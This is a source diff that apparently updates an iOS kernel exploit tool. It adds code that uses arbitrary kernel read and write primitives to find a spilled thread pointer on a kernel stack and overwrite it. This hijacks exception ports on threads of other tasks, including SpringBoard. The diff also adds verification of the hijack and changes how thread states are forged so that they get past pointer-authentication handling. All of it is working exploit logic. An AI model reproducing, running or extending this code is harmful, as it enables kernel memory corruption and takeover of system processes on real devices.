@@ -1815,6 +1815,29 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
     return ok;
 }
 
+// 27.0 thread_set_exception_ports_internal keeps the target tro pointer in
+// x27 across the contended lck_mtx_lock. The blocked helper's saved state
+// exposes x27 at kstack+0x40, and the lck_mtx_lock frame keeps it at
+// fp-0x48. Find it with small 8-byte reads only (bulk-reading a stack page
+// can wedge the Terminus transport).
+static uint64_t rc_find_spilled_dummy_tro(uint64_t kstack, uint64_t dummyTro)
+{
+    if (!is_kaddr_valid(kstack) || !dummyTro) return 0;
+    if (kread64(kstack + 0x40) == dummyTro) return kstack + 0x40;
+    uint64_t fp = kread64(kstack + 0x50);
+    uint64_t sp = kread64(kstack + 0x60);
+    for (int i = 0; i < 24; i++) {
+        if (!is_kaddr_valid(fp) || fp <= sp || fp >= kstack) break;
+        uint64_t slot = fp - 0x48;
+        if (is_kaddr_valid(slot) && kread64(slot) == dummyTro)
+            return slot;
+        uint64_t prev = kread_ptr(fp);
+        if (!is_kaddr_valid(prev) || prev == fp) break;
+        fp = prev;
+    }
+    return 0;
+}
+
 static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass) {
     bool success = false;
     bool stopGateLandedInDance = false;   // round 43: gate-aware wedge declaration
@@ -1975,6 +1998,29 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         }
         usleep(100);
 
+        uint64_t needleVal = g_RC_dummyThreadTro;
+        uint64_t exactSlot = rc_find_spilled_dummy_tro(kstack, needleVal);
+        if (exactSlot) {
+            if (thread_get_task(currThread) == g_RC_taskAddr) {
+                uint64_t tro = thread_get_t_tro(currThread);
+                if (is_kaddr_valid(tro)) {
+                    kwrite64(exactSlot, tro);
+                    success = true;
+                    printf("[RC] arm: patched exact x27 spill slot=%#llx "
+                           "dummyTro=%#llx -> targetTro=%#llx\n",
+                           (unsigned long long)exactSlot,
+                           (unsigned long long)needleVal,
+                           (unsigned long long)tro);
+                    break;
+                }
+            } else {
+                RC_DEBUG("[%s:%d] target thread gone mid tro-dance — aborting "
+                         "this thread's arming with no write\n",
+                         __FUNCTION__, __LINE__);
+                break;
+            }
+        }
+
         uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
         if (!is_kaddr_valid(pageBase)) {
             if (logMiss) printf("[%s:%d] invalid helper stack probe page %#llx\n",
@@ -1985,7 +2031,6 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         memset(dataBuff, 0, 0x1000);
         kreadbuf(pageBase, &dataBuff, 0x1000);
 
-        uint64_t needleVal = g_RC_dummyThreadTro;
         void *match = memmem(dataBuff, 0x1000, &needleVal, sizeof(needleVal));
         if (!match) {
             if (logMiss) printf("[%s:%d] Couldn't find g_RC_dummyThreadTro\n", __FUNCTION__, __LINE__);
@@ -2007,9 +2052,6 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         } else {
             if (logMiss) printf("[%s:%d] Wrong tro (%#llx/%#llx != %#llx). Retry...\n",
                    __FUNCTION__, __LINE__, checkVal, checkVal2, exceptionMask);
-//            printf("[%s:%d] Wrong tro = 0x%llx (kread64 from 0x%llx, trunc_page(kernelSP) = 0x%llx), Retry...\n", __FUNCTION__, __LINE__, checkVal, checkAddr, trunc_page(kernelSP));
-//            khexdump(trunc_page(kernelSP), 0x4000);
-//            while(1) {};
             continue;
         }
 
@@ -2138,6 +2180,40 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         success = false;
     }
 
+    // Kernel-authoritative verification: the 27.0 TRO swap helper can return
+    // without the action slot having been retargeted if its stack frame was
+    // misidentified. Never resume a thread whose exception port is not
+    // actually installed (that is how SpringBoard dies on the synthetic
+    // thread's first fault).
+    if (success && cy_kernel_is_terminus()) {
+        uint64_t targetTro = thread_get_t_tro(currThread);
+        uint64_t expectedPort = task_get_ipc_port_object(task_self(), exceptionPort);
+        bool actionOk = false;
+        uint64_t actions = targetTro ? kread64(targetTro + 0x30) : 0;
+        if (targetTro && expectedPort && is_kaddr_valid(actions)) {
+            uint64_t guardPort = kread_ptr(actions + 12ULL * 0x20ULL);
+            uint64_t badAccPort = kread_ptr(actions + 1ULL * 0x20ULL);
+            actionOk = (guardPort == expectedPort && badAccPort == expectedPort);
+            printf("[RC] arm: action verify thread=%#llx tro=%#llx "
+                   "actions=%#llx guard=%#llx badacc=%#llx expect=%#llx ok=%d\n",
+                   (unsigned long long)currThread,
+                   (unsigned long long)targetTro,
+                   (unsigned long long)actions,
+                   (unsigned long long)guardPort,
+                   (unsigned long long)badAccPort,
+                   (unsigned long long)expectedPort,
+                   actionOk ? 1 : 0);
+        } else {
+            printf("[RC] arm: action verify unavailable thread=%#llx tro=%#llx "
+                   "actions=%#llx expect=%#llx\n",
+                   (unsigned long long)currThread,
+                   (unsigned long long)targetTro,
+                   (unsigned long long)actions,
+                   (unsigned long long)expectedPort);
+        }
+        if (!actionOk) success = false;
+    }
+
     mach_port_deallocate(mach_task_self_, machThread);
     return success;
 }
@@ -2153,12 +2229,14 @@ bool sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
     if (cy_kernel_is_terminus()) {
         // Target thread has ARM_MACHINE_THREAD_DISABLE_USER_JOP set, so the
         // kernel applies exception-reply state with NO_PTRAUTH. Send raw
-        // canonical addresses and drop the kernel-signed flags.
+        // canonical addresses with a zero flags word, exactly as the verified
+        // 24A446 Terminus demo and lara-f2 do for every dispatch state. The
+        // old code only cleared the KERNEL_SIGNED bits and preserved other
+        // flag/diversifier bits, which can make state conversion reject the
+        // reply and crash the target thread.
         if (pc) state->__pc = pc;
         if (lr) state->__lr = lr;
-        state->__flags &= ~(__DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_PC |
-                            __DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_LR |
-                            __DARWIN_ARM_THREAD_STATE64_FLAGS_IB_SIGNED_LR);
+        state->__flags = 0;
         return true;
     }
 
